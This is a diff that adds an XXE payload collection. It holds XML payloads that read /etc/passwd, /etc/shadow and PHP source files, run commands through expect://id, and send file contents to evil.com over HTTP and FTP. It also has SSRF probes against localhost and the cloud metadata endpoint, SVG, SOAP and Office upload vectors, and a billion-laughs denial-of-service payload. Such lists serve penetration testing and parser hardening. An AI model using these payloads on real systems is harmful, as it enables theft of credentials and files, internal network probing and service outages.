@@ -1,0 +1,339 @@
+# ============================================================
+# XXE (XML External Entity) Payloads
+# ============================================================
+# Covers: In-band XXE, Blind XXE, OOB XXE, XInclude, DTD-based
+# ============================================================
+
+# ----------------------------------------------------------
+# BASIC / IN-BAND XXE (File Read)
+# ----------------------------------------------------------
+<?xml version="1.0"?>
+<!DOCTYPE root [<!ENTITY test SYSTEM "file:///etc/passwd">]>
+<root>&test;</root>
+
+<?xml version="1.0"?>
+<!DOCTYPE root [<!ENTITY test SYSTEM "file:///etc/shadow">]>
+<root>&test;</root>
+
+<?xml version="1.0"?>
+<!DOCTYPE root [<!ENTITY test SYSTEM "file:///c:/windows/win.ini">]>
+<root>&test;</root>
+
+<?xml version="1.0"?>
+<!DOCTYPE root [<!ENTITY test SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">]>
+<root>&test;</root>
+
+<?xml version="1.0"?>
+<!DOCTYPE root [<!ENTITY test SYSTEM "file:///proc/self/environ">]>
+<root>&test;</root>
+
+# ----------------------------------------------------------
+# XXE WITH ENTITY IN DIFFERENT LOCATIONS
+# ----------------------------------------------------------
+<?xml version="1.0"?>
+<!DOCTYPE foo [
+  <!ELEMENT foo ANY>
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+<foo>&xxe;</foo>
+
+<?xml version="1.0"?>
+<!DOCTYPE foo [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+<foo>&xxe;</foo>
+
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE root [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+<root><user>&xxe;</user></root>
+
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE root [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+<root><password>&xxe;</password></root>
+
+# ----------------------------------------------------------
+# XXE WITH CDATA & UTF-8
+# ----------------------------------------------------------
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE root [
+  <!ENTITY % start "<![CDATA[">
+  <!ENTITY % file SYSTEM "file:///etc/passwd">
+  <!ENTITY % end "]]>">
+  <!ENTITY % dtd SYSTEM "http://evil.com/combine.dtd">
+  %dtd;
+]>
+<root>&all;</root>
+
+<?xml version="1.0" encoding="utf-8"?>
+<!DOCTYPE root [
+  <!ENTITY % file SYSTEM "file:///etc/passwd">
+  <!ENTITY % dtd SYSTEM "http://evil.com/xxe.dtd">
+  %dtd;
+]>
+<root>&send;</root>
+
+# ----------------------------------------------------------
+# BLIND XXE (Out-of-Band)
+# ----------------------------------------------------------
+<?xml version="1.0"?>
+<!DOCTYPE root [
+  <!ENTITY % file SYSTEM "file:///etc/passwd">
+  <!ENTITY % dtd SYSTEM "http://evil.com/xxe.dtd">
+  %dtd;
+  %send;
+]>
+<root>test</root>
+
+<?xml version="1.0"?>
+<!DOCTYPE root [
+  <!ENTITY % file SYSTEM "file:///etc/hostname">
+  <!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://evil.com/?x=%file;'>">
+  %eval;
+  %exfil;
+]>
+<root>test</root>
+
+# OOB with parameter entities
+<?xml version="1.0"?>
+<!DOCTYPE root [
+  <!ENTITY % file SYSTEM "file:///etc/passwd">
+  <!ENTITY % oobxxe SYSTEM "http://evil.com/?data=%file;">
+  %oobxxe;
+]>
+<root>test</root>
+
+<?xml version="1.0"?>
+<!DOCTYPE root [
+  <!ENTITY % file SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">
+  <!ENTITY % oob SYSTEM "http://evil.com/?file=%file;">
+  %oob;
+]>
+<root>test</root>
+
+# ----------------------------------------------------------
+# BLIND XXE WITH ERROR MESSAGES
+# ----------------------------------------------------------
+<?xml version="1.0"?>
+<!DOCTYPE root [
+  <!ENTITY % file SYSTEM "file:///etc/passwd">
+  <!ENTITY % eval "<!ENTITY &#x25; error SYSTEM 'file:///nonexistent/%file;'>">
+  %eval;
+  %error;
+]>
+<root>test</root>
+
+<?xml version="1.0"?>
+<!DOCTYPE root [
+  <!ENTITY % file SYSTEM "file:///etc/shadow">
+  <!ENTITY % eval "<!ENTITY &#x25; error SYSTEM 'file:///fake/%file;'>">
+  %eval;
+  %error;
+]>
+<root>test</root>
+
+# ----------------------------------------------------------
+# XXE VIA DTD (Server-Side)
+# ----------------------------------------------------------
+<?xml version="1.0"?>
+<!DOCTYPE root [
+  <!ENTITY % dtd SYSTEM "http://evil.com/evil.dtd">
+  %dtd;
+]>
+<root>&xxe;</root>
+
+<?xml version="1.0"?>
+<!DOCTYPE root SYSTEM "http://evil.com/evil.dtd">
+<root>test</root>
+
+# ----------------------------------------------------------
+# XXE - SSRF / INTERNAL PORT SCANNING
+# ----------------------------------------------------------
+<?xml version="1.0"?>
+<!DOCTYPE root [<!ENTITY test SYSTEM "http://127.0.0.1:80/">]>
+<root>&test;</root>
+
+<?xml version="1.0"?>
+<!DOCTYPE root [<!ENTITY test SYSTEM "http://127.0.0.1:8080/">]>
+<root>&test;</root>
+
+<?xml version="1.0"?>
+<!DOCTYPE root [<!ENTITY test SYSTEM "http://127.0.0.1:3306/">]>
+<root>&test;</root>
+
+<?xml version="1.0"?>
+<!DOCTYPE root [<!ENTITY test SYSTEM "http://169.254.169.254/latest/meta-data/">]>
+<root>&test;</root>
+
+<?xml version="1.0"?>
+<!DOCTYPE root [<!ENTITY test SYSTEM "http://localhost:8080/actuator">]>
+<root>&test;</root>
+
+<?xml version="1.0"?>
+<!DOCTYPE root [<!ENTITY test SYSTEM "http://192.168.1.1/">]>
+<root>&test;</root>
+
+# ----------------------------------------------------------
+# XXE - PHP WrappER BASED
+# ----------------------------------------------------------
+<?xml version="1.0"?>
+<!DOCTYPE root [<!ENTITY test SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">]>
+<root>&test;</root>
+
+<?xml version="1.0"?>
+<!DOCTYPE root [<!ENTITY test SYSTEM "php://filter/convert.base64-encode/resource=config.php">]>
+<root>&test;</root>
+
+<?xml version="1.0"?>
+<!DOCTYPE root [<!ENTITY test SYSTEM "php://filter/convert.base64-encode/resource=index.php">]>
+<root>&test;</root>
+
+<?xml version="1.0"?>
+<!DOCTYPE root [<!ENTITY test SYSTEM "php://filter/read=convert.base64-encode/resource=admin.php">]>
+<root>&test;</root>
+
+<?xml version="1.0"?>
+<!DOCTYPE root [<!ENTITY test SYSTEM "expect://id">]>
+<root>&test;</root>
+
+# ----------------------------------------------------------
+# XXE - XInclude (when XML parsing used for SOAP/HTML)
+# ----------------------------------------------------------
+<root xmlns:xi="http://www.w3.org/2001/XInclude">
+<xi:include href="file:///etc/passwd" parse="text"/>
+</root>
+
+<root xmlns:xi="http://www.w3.org/2001/XInclude">
+<xi:include href="file:///etc/shadow" parse="text"/>
+</root>
+
+<root xmlns:xi="http://www.w3.org/2001/XInclude">
+<xi:include href="php://filter/convert.base64-encode/resource=/etc/passwd" parse="text"/>
+</root>
+
+<payment xmlns:xi="http://www.w3.org/2001/XInclude">
+<xi:include href="file:///etc/passwd" parse="text"/>
+</payment>
+
+# ----------------------------------------------------------
+# XXE - SVG-BASED (UPLOAD VECTORS)
+# ----------------------------------------------------------
+<?xml version="1.0" standalone="yes"?>
+<!DOCTYPE svg [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<svg width="500" height="500" xmlns="http://www.w3.org/2000/svg">
+  <text x="10" y="50" font-size="20">&xxe;</text>
+</svg>
+
+<?xml version="1.0" standalone="yes"?>
+<!DOCTYPE svg [
+  <!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">
+]>
+<svg width="500" height="500" xmlns="http://www.w3.org/2000/svg">
+  <text x="10" y="50" font-size="20">&xxe;</text>
+</svg>
+
+<?xml version="1.0"?>
+<!DOCTYPE svg [
+  <!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/">
+]>
+<svg xmlns="http://www.w3.org/2000/svg" width="200" height="200">
+  <text font-family="Verdana" font-size="10" x="10" y="20">&xxe;</text>
+</svg>
+
+# ----------------------------------------------------------
+# XXE - EXCEL / DOCX / OOXML (ZIP + XML)
+# ----------------------------------------------------------
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE root [
+  <!ENTITY % file SYSTEM "file:///etc/passwd">
+  <!ENTITY % dtd SYSTEM "http://evil.com/xxe.dtd">
+  %dtd;
+]>
+<root>&send;</root>
+
+# ----------------------------------------------------------
+# XXE - SOAP XML
+# ----------------------------------------------------------
+<soap:Body>
+  <!DOCTYPE foo [
+    <!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+  <foo>&xxe;</foo>
+</soap:Body>
+
+<soap:Body>
+  <!DOCTYPE foo [
+    <!ENTITY xxe SYSTEM "http://evil.com/exfil">]>
+  <foo>&xxe;</foo>
+</soap:Body>
+
+# ----------------------------------------------------------
+# XXE - BLIND WITH FTP OOB
+# ----------------------------------------------------------
+<?xml version="1.0"?>
+<!DOCTYPE root [
+  <!ENTITY % file SYSTEM "file:///etc/passwd">
+  <!ENTITY % oob SYSTEM "ftp://evil.com:21/%file;">
+  %oob;
+]>
+<root>test</root>
+
+# ----------------------------------------------------------
+# XXE - DENIAL OF SERVICE (BILLION LAUGHS / YAML BOMB)
+# ----------------------------------------------------------
+<?xml version="1.0"?>
+<!DOCTYPE lolz [
+  <!ENTITY lol "lol">
+  <!ENTITY lol2 "&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;">
+  <!ENTITY lol3 "&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;">
+  <!ENTITY lol4 "&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;">
+]>
+<root>&lol4;</root>
+
+# ----------------------------------------------------------
+# XXE - DOCX/OFFICE DOCUMENT XXE
+# ----------------------------------------------------------
+<?xml version="1.0" encoding="UTF-8" standalone="yes"?>
+<!DOCTYPE foo [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+<foo>&xxe;</foo>
+
+# ----------------------------------------------------------
+# XXE - BLIND XXE WITH HTML EXFILTRATION
+# ----------------------------------------------------------
+<?xml version="1.0"?>
+<!DOCTYPE root [
+  <!ENTITY % file SYSTEM "file:///etc/passwd">
+  <!ENTITY % dtd SYSTEM "http://evil.com/xxe_html.dtd">
+  %dtd;
+]>
+<html xmlns="http://www.w3.org/1999/xhtml">
+  <head><title>XXE Test</title></head>
+  <body>&exfil;</body>
+</html>
+
+# ----------------------------------------------------------
+# XXE - ENCODING BYPASSES
+# ----------------------------------------------------------
+<?xml version="1.0" encoding="UTF-16"?>
+<!DOCTYPE root [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+<root>&xxe;</root>
+
+<?xml version="1.0" encoding="UTF-16LE"?>
+<!DOCTYPE root [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+<root>&xxe;</root>
+
+<?xml version="1.0" encoding="ISO-8859-1"?>
+<!DOCTYPE root [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+<root>&xxe;</root>
+
+# ----------------------------------------------------------
+# XXE - JAVA-BASED (HANDLER IN CONTENT TYPE)
+# ----------------------------------------------------------
+Content-Type: application/xml
+Content-Type: text/xml
+Content-Type: application/xhtml+xml
+Content-Type: application/soap+xml
+Content-Type: application/rss+xml
+Content-Type: application/rdf+xml
+Content-Type: image/svg+xml
